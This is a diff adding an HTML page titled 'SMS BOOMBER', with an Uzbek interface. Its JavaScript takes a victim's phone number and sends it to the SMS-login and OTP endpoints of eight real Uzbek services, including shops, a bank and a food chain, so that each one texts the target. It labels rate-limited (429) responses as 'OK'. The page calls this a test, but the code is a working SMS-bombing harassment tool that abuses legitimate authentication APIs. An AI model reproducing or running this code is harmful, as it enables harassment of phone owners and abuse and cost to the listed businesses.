@@ -1,0 +1,157 @@
+<!DOCTYPE html>
+<html lang="uz" class="scroll-smooth">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>SMS BOOMBER — Professional</title>
+  <script src="https://cdn.tailwindcss.com"></script>
+  <script>
+    tailwind.config = {
+      darkMode: 'class',
+      theme: { extend: { colors: { primary: '#10b981', primarydark: '#059669' } } }
+    }
+  </script>
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.0/css/all.min.css"/>
+</head>
+<body class="bg-gray-50 dark:bg-gray-900 text-gray-900 dark:text-gray-100 min-h-screen transition-colors">
+
+  <div class="container mx-auto max-w-2xl px-4 py-8">
+    <div class="bg-white dark:bg-gray-800 rounded-2xl shadow-xl overflow-hidden">
+      
+      <div class="bg-gradient-to-r from-emerald-600 to-teal-600 p-6 text-white">
+        <div class="flex items-center justify-between">
+          <h1 class="text-2xl md:text-3xl font-bold italic">SMS BOOMBER</h1>
+          <button id="themeToggle" class="text-white text-2xl" aria-label="Tema">
+            <i class="fas fa-moon"></i>
+          </button>
+        </div>
+        <p class="mt-2 opacity-90">Nomerlarga SMS yuborish vositasi</p>
+      </div>
+
+      <div class="p-6 md:p-8">
+        <label for="phone" class="block text-sm font-medium mb-2">Telefon raqami (998XXXXXXXXX)</label>
+        <div class="flex flex-col sm:flex-row gap-3">
+          <input 
+            type="tel" id="phone" placeholder="998901234567" maxlength="12"
+            class="flex-1 px-4 py-3 border dark:border-gray-600 rounded-lg focus:ring-2 focus:ring-primary dark:bg-gray-700 outline-none"
+          />
+          <button id="checkBtn" class="bg-primary hover:bg-primarydark px-6 py-3 rounded-lg text-white font-medium flex items-center justify-center gap-2 disabled:opacity-50 transition-all">
+            <i class="fas fa-play"></i> Testni boshlash
+          </button>
+        </div>
+        <p id="phoneError" class="text-red-500 text-sm mt-2 hidden">Raqam noto'g'ri kiritilgan!</p>
+
+        <div class="mt-4 flex gap-3">
+          <button id="stopBtn" class="hidden bg-rose-600 hover:bg-rose-700 px-5 py-2 rounded-lg text-white font-medium transition-all">
+            <i class="fas fa-stop"></i> To‘xtatish
+          </button>
+          <button id="resetBtn" class="hidden bg-gray-500 hover:bg-gray-600 px-5 py-2 rounded-lg text-white font-medium transition-all">
+            <i class="fas fa-redo"></i> Tozalash
+          </button>
+        </div>
+      </div>
+
+      <div id="results" class="px-6 md:px-8 pb-8"></div>
+    </div>
+  </div>
+
+  <script>
+    // --- TEMA SOZLAMALARI ---
+    const html = document.documentElement;
+    const themeToggle = document.getElementById('themeToggle');
+    
+    if (localStorage.getItem('darkMode') === 'true') {
+      html.classList.add('dark');
+      themeToggle.innerHTML = '<i class="fas fa-sun"></i>';
+    }
+
+    themeToggle.onclick = () => {
+      html.classList.toggle('dark');
+      localStorage.setItem('darkMode', html.classList.contains('dark'));
+      themeToggle.innerHTML = html.classList.contains('dark') ? '<i class="fas fa-sun"></i>' : '<i class="fas fa-moon"></i>';
+    };
+
+    // --- ASOSIY LOGIKA ---
+    const phoneInput = document.getElementById('phone');
+    const checkBtn = document.getElementById('checkBtn');
+    const stopBtn = document.getElementById('stopBtn');
+    const resetBtn = document.getElementById('resetBtn');
+    const resultsDiv = document.getElementById('results');
+
+    let abortController = null;
+
+    // Xizmatlar ro'yxati (Barcha API formatlari to'g'rilandi)
+    const services = [
+      { name: "100k.uz", url: "https://api.100k.uz/api/auth/sms-login", key: "phone", plus: true },
+      { name: "Alifshop", url: "https://gw.alifshop.uz/web/client/auth/request-login", key: "phone", plus: false },
+      { name: "Uybor.uz", url: "https://api.uybor.uz/api/v1/auth/code", key: "phone", plus: true },
+      { name: "Soff.uz", url: "https://api.soff.uz/auth/register/", key: "phone_or_email", plus: true, extra: {role: "customer"} },
+      { name: "Dafna.uz", url: "https://dafna.uz/api/send-code", key: "phone", plus: false },
+      { name: "Oqtepa Lavash", url: "https://oqtepalavash.uz/api/sms/Send", key: "phone", plus: false },
+      { name: "Brandstore", url: "https://api.brandstore.uz/api/auth/code/create/", key: "phone", plus: false },
+      { name: "Multibank", url: "https://auth.multibank.uz/api/otp-by-phone", key: "phone", plus: false }
+    ];
+
+    async function startTest() {
+      const rawPhone = phoneInput.value.replace(/\D/g, '');
+      if (!/^998\d{9}$/.test(rawPhone)) {
+        document.getElementById('phoneError').classList.remove('hidden');
+        return;
+      }
+      document.getElementById('phoneError').classList.add('hidden');
+
+      checkBtn.disabled = true;
+      stopBtn.classList.remove('hidden');
+      resetBtn.classList.add('hidden');
+      resultsDiv.innerHTML = '<div class="space-y-3" id="items"></div>';
+      const itemsDiv = document.getElementById('items');
+
+      abortController = new AbortController();
+
+      for (const s of services) {
+        if (abortController.signal.aborted) break;
+
+        const item = document.createElement('div');
+        item.className = "p-4 bg-gray-50 dark:bg-gray-700 rounded-lg border dark:border-gray-600 flex justify-between items-center animate-pulse";
+        item.innerHTML = `<span>${s.name}</span> <span class="text-orange-500"><i class="fas fa-spinner fa-spin"></i></span>`;
+        itemsDiv.appendChild(item);
+
+        const phoneVal = s.plus ? `+${rawPhone}` : rawPhone;
+        const payload = { [s.key]: phoneVal, ...s.extra };
+
+        try {
+          const res = await fetch(s.url, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify(payload),
+            signal: abortController.signal
+          });
+
+          item.classList.remove('animate-pulse');
+          if (res.ok || [400, 422, 429].includes(res.status)) {
+            item.innerHTML = `<span>${s.name}</span> <span class="text-emerald-500 font-bold"><i class="fas fa-check"></i> OK</span>`;
+            item.className += " border-l-4 border-l-emerald-500";
+          } else {
+            item.innerHTML = `<span>${s.name}</span> <span class="text-rose-500 font-bold">Xato: ${res.status}</span>`;
+          }
+        } catch (e) {
+          item.classList.remove('animate-pulse');
+          item.innerHTML = `<span>${s.name}</span> <span class="text-gray-400 text-sm italic">CORS / Bloklandi</span>`;
+        }
+      }
+
+      finish();
+    }
+
+    function finish() {
+      checkBtn.disabled = false;
+      stopBtn.classList.add('hidden');
+      resetBtn.classList.remove('hidden');
+    }
+
+    checkBtn.onclick = startTest;
+    stopBtn.onclick = () => abortController && abortController.abort();
+    resetBtn.onclick = () => { resultsDiv.innerHTML = ''; resetBtn.classList.add('hidden'); };
+  </script>
+</body>
+</html>
